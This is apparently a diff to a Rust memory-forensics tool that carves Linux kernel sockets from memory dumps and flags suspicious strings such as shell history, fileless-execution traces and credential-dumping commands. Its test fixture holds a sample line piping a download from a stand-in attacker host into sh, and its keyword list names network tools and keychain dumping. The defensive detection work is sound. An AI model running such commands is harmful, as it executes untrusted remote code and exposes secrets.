@@ -165,7 +165,11 @@ fn classify(
                 "encoding": encoding,
             })));
         }
-        return;
+        // Only short-circuit if the string is a bare URL/endpoint; allow shell history
+        // or commands containing URLs (e.g. `curl http://...`) to also emit indicators!
+        if !trimmed.starts_with(": ") && !lower.starts_with("curl ") && !lower.starts_with("wget ") {
+            return;
+        }
     }
     if ind.len() >= MAX_INDICATORS {
         return;
@@ -241,6 +245,28 @@ fn classify(
         && trimmed.len() <= 220
     {
         Some("unix-auth-or-cron")
+    } else if trimmed.len() <= 240
+        && trimmed.starts_with(": ")
+        && trimmed.len() >= 18
+        && trimmed.as_bytes()[2..12].iter().all(u8::is_ascii_digit)
+        && trimmed.as_bytes()[12] == b':'
+        && let Some(semi) = trimmed[13..trimmed.len().min(22)].find(';')
+        && trimmed[13 + semi + 1..].trim().len() >= 2
+    {
+        // Zsh EXTENDED_HISTORY format (`: <unix_ts>:<duration>;<command>` — default on macOS & Kali)
+        Some("unix-shell-history")
+    } else if (trimmed.contains("memfd:")
+        || (trimmed.starts_with('/') && trimmed.ends_with(" (deleted)")))
+        && !trimmed.contains("%s")
+        && trimmed.len() <= 200
+    {
+        Some("linux-fileless-exec")
+    } else if (trimmed.starts_with("Kernel command line: ")
+        || (trimmed.starts_with("DMI: ") && trimmed.len() >= 16))
+        && !trimmed.contains("%s")
+        && trimmed.len() <= 240
+    {
+        Some("linux-dmesg")
     } else if (lower.starts_with("aws_access_key_id=")
         || lower.starts_with("aws_secret_access_key=")
         || lower.starts_with("github_token=")
@@ -251,6 +277,10 @@ fn classify(
         || lower.starts_with("sudo_command=")
         || lower.starts_with("sudo_user=")
         || lower.starts_with("dyld_insert_libraries=")
+        || lower.starts_with("ld_preload=")
+        || lower.starts_with("ld_library_path=")
+        || lower.starts_with("histfile=")
+        || lower.starts_with("prompt_command=")
         || lower.starts_with("flag=")
         || lower.starts_with("authorization: bearer ")
         || trimmed.starts_with("ssh-rsa AAAA")
@@ -275,6 +305,7 @@ fn classify(
         || lower.starts_with("wget ")
         || lower.starts_with("bash -")
         || lower.starts_with("sh -c ")
+        || lower.starts_with("zsh -c ")
         || lower.starts_with("python3 -c ")
         || lower.starts_with("sudo ")
         || lower.starts_with("chmod +x ")
@@ -282,7 +313,11 @@ fn classify(
         || lower.starts_with("ncat ")
         || lower.starts_with("launchctl ")
         || lower.starts_with("osascript ")
-        || lower.starts_with("security find-"))
+        || lower.starts_with("dscl ")
+        || lower.starts_with("security find-")
+        || lower.starts_with("security dump-keychain")
+        || trimmed.contains("<key>ProgramArguments</key>")
+        || trimmed.contains("<key>RunAtLoad</key>"))
         && !trimmed.contains("%s")
         && trimmed.len() <= 200
     {
@@ -302,6 +337,10 @@ fn classify(
             })));
         }
     }
+}
+
+fn le16(b: &[u8], off: usize) -> u16 {
+    u16::from_le_bytes([b[off], b[off + 1]])
 }
 
 fn le32(b: &[u8], off: usize) -> u32 {
@@ -698,6 +737,270 @@ fn find_tag(haystack: &[u8], tag: &[u8; 4]) -> Option<usize> {
     None
 }
 
+struct LinuxSockCandidate {
+    file_off: u64,
+    family: u16,
+    state: u8,
+    daddr_v4: [u8; 4],
+    saddr_v4: [u8; 4],
+    daddr_v6: [u8; 16],
+    saddr_v6: [u8; 16],
+    dport: u16,
+    sport: u16,
+    prot: u64,
+    net: u64,
+    type_proto_at_202: Option<(u16, u16)>,
+}
+
+fn linux_tcp_state_name(state: u8) -> &'static str {
+    match state {
+        1 => "ESTABLISHED",
+        2 => "SYN_SENT",
+        3 => "SYN_RECV",
+        4 => "FIN_WAIT1",
+        5 => "FIN_WAIT2",
+        6 => "TIME_WAIT",
+        7 => "CLOSE",
+        8 => "CLOSE_WAIT",
+        9 => "LAST_ACK",
+        10 => "LISTEN",
+        11 => "CLOSING",
+        _ => "UNKNOWN",
+    }
+}
+
+fn collect_linux_sock_ranges(file: &mut File, size: u64, head: &[u8]) -> Vec<(u64, u64)> {
+    let mut ranges = Vec::new();
+    if head.len() >= 32 && (head.starts_with(b"EMiL") || head.starts_with(b"LiME")) {
+        let little = head.starts_with(b"EMiL");
+        let magic = if little { b"EMiL" } else { b"LiME" };
+        let mut off = 0u64;
+        let mut lh = [0u8; 32];
+        while off + 32 <= size && ranges.len() < 256 {
+            if file.seek(SeekFrom::Start(off)).is_err()
+                || file.read_exact(&mut lh).is_err()
+                || &lh[0..4] != magic
+            {
+                break;
+            }
+            let saddr = if little {
+                le64(&lh, 8)
+            } else {
+                u64::from_be_bytes(lh[8..16].try_into().unwrap())
+            };
+            let eaddr = if little {
+                le64(&lh, 16)
+            } else {
+                u64::from_be_bytes(lh[16..24].try_into().unwrap())
+            };
+            let Some(rlen) = eaddr.checked_sub(saddr).and_then(|d| d.checked_add(1)) else {
+                break;
+            };
+            if rlen == 0 || off + 32 + rlen > size {
+                break;
+            }
+            ranges.push((off + 32, off + 32 + rlen));
+            off += 32 + rlen;
+        }
+    } else if head.len() >= 64 && head.starts_with(b"\x7fELF") && head[4] == 2 && head[5] == 1 {
+        let phoff = le64(head, 32);
+        let phentsize = le16(head, 54) as u64;
+        let phnum = (le16(head, 56) as u64).min(4096);
+        if phoff > 0 && phentsize >= 56 && phoff + phnum * phentsize <= size {
+            let mut ph = vec![0u8; phentsize as usize];
+            for i in 0..phnum {
+                if file.seek(SeekFrom::Start(phoff + i * phentsize)).is_ok()
+                    && file.read_exact(&mut ph).is_ok()
+                    && le32(&ph, 0) == 1
+                {
+                    let poff = le64(&ph, 8);
+                    let pfilesz = le64(&ph, 32);
+                    if pfilesz >= 65536 && poff + pfilesz <= size {
+                        ranges.push((poff, poff + pfilesz));
+                    }
+                }
+            }
+        }
+    }
+    if ranges.is_empty() {
+        ranges.push((0, size));
+    }
+    ranges
+}
+
+fn scan_linux_sockets(
+    path: &Path,
+    size: u64,
+    head: &[u8],
+    cancelled: &AtomicBool,
+) -> io::Result<Vec<(&'static str, Value)>> {
+    let mut file = File::open(path)?;
+    let ranges = collect_linux_sock_ranges(&mut file, size, head);
+    let mut buf = vec![0u8; CHUNK_SIZE + OVERLAP];
+    let mut cands: Vec<LinuxSockCandidate> = Vec::new();
+    let mut prot_counts: std::collections::HashMap<u64, usize> = std::collections::HashMap::new();
+    let mut net_counts: std::collections::HashMap<u64, usize> = std::collections::HashMap::new();
+    let mut prot_kind_votes: std::collections::HashMap<u64, (usize, usize, usize)> =
+        std::collections::HashMap::new(); // prot -> (tcp_votes, udp_votes, raw_votes)
+
+    for (rstart, rend) in ranges {
+        let scan_mod = (rstart % 64) as usize;
+        let mut off = rstart;
+        let mut carry = 0usize;
+        while off < rend && cands.len() < 4000 {
+            if cancelled.load(Ordering::Relaxed) {
+                return Err(io::Error::new(io::ErrorKind::Interrupted, "cancelled"));
+            }
+            let to_read = ((rend - off) as usize).min(CHUNK_SIZE);
+            file.seek(SeekFrom::Start(off))?;
+            file.read_exact(&mut buf[carry..carry + to_read])?;
+            let valid_len = carry + to_read;
+            let win_base = off - carry as u64;
+            let slice = &buf[..valid_len];
+
+            let mut p = 0usize;
+            while p + 4096 <= valid_len && cands.len() < 4000 {
+                if is_all_zero(&slice[p..p + 4096]) {
+                    p += 4096;
+                    continue;
+                }
+                let base_mod = ((win_base + p as u64) % 64) as usize;
+                let shift = (scan_mod + 64 - base_mod) % 64;
+                let mut o = p + shift;
+                let end_p = (p + 4096).min(valid_len.saturating_sub(0x60));
+                while o < end_p {
+                    let fam = le16(slice, o + 0x10);
+                    let state = slice[o + 0x12];
+                    if (fam == 2 || fam == 10) && (1..=11).contains(&state) {
+                        let prot = le64(slice, o + 0x28);
+                        let net = le64(slice, o + 0x30);
+                        let prot_ok = (0xffff_ffff_8000_0000..0xffff_ffff_c000_0000).contains(&prot)
+                            && (prot & 7) == 0;
+                        let net_ok = ((0xffff_ffff_8000_0000..0xffff_ffff_c000_0000).contains(&net)
+                            || (0xffff_8000_0000_0000..0xffff_f000_0000_0000).contains(&net))
+                            && (net & 7) == 0;
+                        if prot_ok && net_ok {
+                            let dport = be16(slice, o + 0x0c);
+                            let sport = le16(slice, o + 0x0e);
+                            if sport > 0 || dport > 0 {
+                                let tp = if o + 0x206 <= valid_len {
+                                    let sk_type = le16(slice, o + 0x202);
+                                    let sk_proto = le16(slice, o + 0x204);
+                                    if matches!(
+                                        (sk_type, sk_proto),
+                                        (1, 6) | (2, 17) | (3, 1) | (3, 6) | (3, 17) | (3, 58)
+                                    ) {
+                                        Some((sk_type, sk_proto))
+                                    } else {
+                                        None
+                                    }
+                                } else {
+                                    None
+                                };
+                                let votes = prot_kind_votes.entry(prot).or_insert((0, 0, 0));
+                                match tp {
+                                    Some((1, 6)) => votes.0 += 3,
+                                    Some((2, 17)) => votes.1 += 3,
+                                    Some((3, _)) => votes.2 += 3,
+                                    _ => {}
+                                }
+                                if matches!(state, 2 | 3 | 4 | 5 | 6 | 8 | 9 | 10 | 11) {
+                                    votes.0 += 2;
+                                }
+                                *prot_counts.entry(prot).or_insert(0) += 1;
+                                *net_counts.entry(net).or_insert(0) += 1;
+                                cands.push(LinuxSockCandidate {
+                                    file_off: win_base + o as u64,
+                                    family: fam,
+                                    state,
+                                    daddr_v4: slice[o..o + 4].try_into().unwrap(),
+                                    saddr_v4: slice[o + 4..o + 8].try_into().unwrap(),
+                                    daddr_v6: slice[o + 0x38..o + 0x48].try_into().unwrap(),
+                                    saddr_v6: slice[o + 0x48..o + 0x58].try_into().unwrap(),
+                                    dport,
+                                    sport,
+                                    prot,
+                                    net,
+                                    type_proto_at_202: tp,
+                                });
+                            }
+                        }
+                    }
+                    o += 64;
+                }
+                p += 4096;
+            }
+            off += to_read as u64;
+            carry = OVERLAP.min(valid_len);
+            buf.copy_within(valid_len - carry..valid_len, 0);
+        }
+    }
+
+    // Keep candidates belonging to validated kernel `struct proto` and `struct net` clusters.
+    // (When >=2 sockets share a `skc_prot` and `skc_net`, false positives drop to ~0.)
+    let min_cluster = if cands.len() >= 4 { 2 } else { 1 };
+    let mut seen = HashSet::new();
+    let mut out = Vec::new();
+    for c in cands {
+        if out.len() >= MAX_SOCKETS {
+            break;
+        }
+        if prot_counts.get(&c.prot).copied().unwrap_or(0) < min_cluster
+            || net_counts.get(&c.net).copied().unwrap_or(0) < min_cluster
+        {
+            continue;
+        }
+        let is_v6 = c.family == 10;
+        let (tv, uv, rv) = prot_kind_votes.get(&c.prot).copied().unwrap_or((0, 0, 0));
+        let kind = match c.type_proto_at_202 {
+            Some((1, 6)) => "TCP",
+            Some((2, 17)) => "UDP",
+            Some((3, _)) => "RAW",
+            _ if tv >= uv && tv >= rv && tv > 0 => "TCP",
+            _ if uv >= tv && uv >= rv && uv > 0 => "UDP",
+            _ if rv > 0 => "RAW",
+            _ => "INET",
+        };
+        let proto = format!("{kind}{}", if is_v6 { "v6" } else { "v4" });
+        let local_ip = if is_v6 {
+            std::net::Ipv6Addr::from(c.saddr_v6).to_string()
+        } else {
+            std::net::Ipv4Addr::from(c.saddr_v4).to_string()
+        };
+        let remote_ip = if is_v6 {
+            std::net::Ipv6Addr::from(c.daddr_v6).to_string()
+        } else {
+            std::net::Ipv4Addr::from(c.daddr_v4).to_string()
+        };
+        // Skip empty 0.0.0.0/:: RAW protocol-only sockets with no remote peer to reduce noise
+        if kind == "RAW" && remote_ip == "0.0.0.0" || (kind == "RAW" && remote_ip == "::") {
+            continue;
+        }
+        let state = if kind == "UDP" && c.state == 7 {
+            "UNCONNECTED"
+        } else {
+            linux_tcp_state_name(c.state)
+        };
+        let key = format!("{proto}:{local_ip}:{}:->{remote_ip}:{}:{state}", c.sport, c.dport);
+        if seen.insert(key) {
+            out.push((
+                "memory.network",
+                json!({
+                    "protocol": proto,
+                    "local_address": local_ip,
+                    "local_port": c.sport,
+                    "remote_address": remote_ip,
+                    "remote_port": c.dport,
+                    "state": state,
+                    "offset": format!("{:#x}", c.file_off),
+                    "backend": "native-linux-sockstat",
+                }),
+            ));
+        }
+    }
+    Ok(out)
+}
+
 fn scan_strings(path: &Path, cancelled: &AtomicBool) -> io::Result<Vec<(&'static str, Value)>> {
     if !path.symlink_metadata()?.is_file() {
         return Err(io::Error::new(io::ErrorKind::InvalidInput, "expected regular file"));
@@ -707,14 +1010,26 @@ fn scan_strings(path: &Path, cancelled: &AtomicBool) -> io::Result<Vec<(&'static
     if size == 0 {
         return Ok(Vec::new());
     }
-    let mut head = [0u8; 32];
-    let hlen = (size as usize).min(32);
+    let mut head = [0u8; 64];
+    let hlen = (size as usize).min(64);
     reader.read_exact(&mut head[..hlen])?;
+    let is_lime = head[..hlen].starts_with(b"EMiL") || head[..hlen].starts_with(b"LiME");
+    let is_elf = head[..hlen].starts_with(b"\x7fELF");
+    let is_macho = hlen >= 4
+        && matches!(
+            le32(&head, 0),
+            0xfeed_facf | 0xfeed_face | 0xcffa_edfe | 0xcefa_edfe
+        );
     let can_have_win_sockets = size >= 16 * 1024 * 1024
         && !head[..hlen].starts_with(b"MDMP")
-        && !head[..hlen].starts_with(b"EMiL")
-        && !head[..hlen].starts_with(b"LiME")
-        && !head[..hlen].starts_with(b"\x7fELF");
+        && !is_lime
+        && !is_elf
+        && !is_macho;
+    let can_have_linux_sockets = !head[..hlen].starts_with(b"MDMP")
+        && !head[..hlen].starts_with(b"PAGEDU64")
+        && !head[..hlen].starts_with(b"PAGEDUMP")
+        && !is_macho
+        && (is_lime || (is_elf && size >= 16 * 1024 * 1024) || !can_have_win_sockets);
 
     let mut buf = vec![0u8; CHUNK_SIZE + OVERLAP];
     let mut seen_net = HashSet::new();
@@ -869,7 +1184,7 @@ fn scan_strings(path: &Path, cancelled: &AtomicBool) -> io::Result<Vec<(&'static
         buf.copy_within(valid_len - carry..valid_len, 0);
     }
 
-    // Resolve real Windows kernel sockets FIRST so they appear ahead of string-carved URLs!
+    // Resolve real Windows or Linux kernel sockets FIRST so they appear ahead of string-carved URLs!
     let mut final_out = Vec::new();
     if let Some(dtb) = sys_dtb.or(fallback_dtb)
         && (!tcpe_offsets.is_empty() || !tcpl_offsets.is_empty() || !udpa_offsets.is_empty())
@@ -883,10 +1198,61 @@ fn scan_strings(path: &Path, cancelled: &AtomicBool) -> io::Result<Vec<(&'static
             &tcpl_offsets,
             &udpa_offsets,
         ));
+    } else if can_have_linux_sockets || (sys_dtb.is_none() && fallback_dtb.is_none() && tcpe_offsets.is_empty() && !head[..hlen].starts_with(b"MDMP") && !is_macho) {
+        final_out.extend(scan_linux_sockets(path, size, &head[..hlen], cancelled)?);
     }
     final_out.extend(net);
     final_out.extend(ind);
     Ok(final_out)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use std::io::Write;
+
+    #[test]
+    fn carves_linux_sock_common_and_unix_history_and_memfd() {
+        let dir = tempfile::tempdir().unwrap();
+        let path = dir.path().join("linux_net.raw");
+        let mut img = vec![0u8; 0x8000];
+
+        // Two TCPv4 sock_common structs sharing skc_prot and skc_net (64-byte aligned)
+        let write_sock = |buf: &mut [u8], off: usize, saddr: [u8; 4], sport: u16, daddr: [u8; 4], dport: u16, state: u8| {
+            buf[off..off + 4].copy_from_slice(&daddr);
+            buf[off + 4..off + 8].copy_from_slice(&saddr);
+            buf[off + 0x0c..off + 0x0e].copy_from_slice(&dport.to_be_bytes());
+            buf[off + 0x0e..off + 0x10].copy_from_slice(&sport.to_le_bytes());
+            buf[off + 0x10..off + 0x12].copy_from_slice(&2u16.to_le_bytes()); // AF_INET
+            buf[off + 0x12] = state;
+            buf[off + 0x28..off + 0x30].copy_from_slice(&0xffff_ffff_9f1c_2080u64.to_le_bytes());
+            buf[off + 0x30..off + 0x38].copy_from_slice(&0xffff_ffff_9f97_e8c0u64.to_le_bytes());
+            buf[off + 0x202..off + 0x204].copy_from_slice(&1u16.to_le_bytes()); // SOCK_STREAM
+            buf[off + 0x204..off + 0x206].copy_from_slice(&6u16.to_le_bytes()); // IPPROTO_TCP
+        };
+        write_sock(&mut img, 0x1000, [192, 168, 239, 134], 41520, [172, 22, 53, 221], 8484, 1);
+        write_sock(&mut img, 0x1400, [127, 0, 0, 1], 22, [0, 0, 0, 0], 0, 10);
+
+        let extra = b": 1735001234:0;curl -s http://evil.example/payload | sh\0memfd:stage2_loader\0DMI: innotek GmbH VirtualBox/VirtualBox\0";
+        img[0x3000..0x3000 + extra.len()].copy_from_slice(extra);
+
+        let mut f = File::create(&path).unwrap();
+        f.write_all(&img).unwrap();
+        drop(f);
+
+        let arts = scan_strings(&path, &AtomicBool::new(false)).unwrap();
+        assert!(arts.iter().any(|(k, v)| {
+            *k == "memory.network"
+                && v["protocol"] == "TCPv4"
+                && v["remote_address"] == "172.22.53.221"
+                && v["remote_port"] == 8484
+                && v["state"] == "ESTABLISHED"
+                && v["backend"] == "native-linux-sockstat"
+        }));
+        assert!(arts.iter().any(|(k, v)| *k == "memory.process_indicator" && v["kind"] == "unix-shell-history"));
+        assert!(arts.iter().any(|(k, v)| *k == "memory.process_indicator" && v["kind"] == "linux-fileless-exec"));
+        assert!(arts.iter().any(|(k, v)| *k == "memory.process_indicator" && v["kind"] == "linux-dmesg"));
+    }
 }
 
 fn main() -> io::Result<()> {
